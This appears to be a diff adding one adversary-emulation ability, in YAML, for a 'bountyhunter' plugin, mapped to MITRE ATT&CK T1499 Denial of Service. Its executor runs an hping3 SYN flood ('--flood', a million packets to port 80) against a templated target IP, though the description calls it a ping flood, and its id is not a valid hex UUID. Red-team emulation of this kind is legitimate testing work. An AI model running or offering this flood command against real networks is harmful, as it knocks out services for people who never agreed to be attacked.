@@ -1,0 +1,32 @@
+- tactic: impact
+  technique_name: Denial of Service
+  technique_id: T1499
+  name: DoS with hping3
+  description: Performs ping flood attack on network targets
+  executors:
+  - name: sh
+    platform: linux
+    command: 'sudo hping3 -S -p 80 -c 1000000 --flood #{bountyhunter.network.ip}'
+    code: null
+    language: null
+    build_target: null
+    payloads:
+    - sandcat.go-linux
+    uploads: []
+    timeout: 1800
+    cleanup: []
+    variations: []
+    additional_info: {}
+  requirements: []
+  privilege: ''
+  repeatable: false
+  buckets:
+  - impact
+  additional_info:
+    success_rate: '1'
+    stealthiness: '1'
+  access: {}
+  singleton: false
+  plugin: bountyhunter
+  delete_payload: true
+  id: 6g109820-6c4d-4378-9a82-17a75323bfda
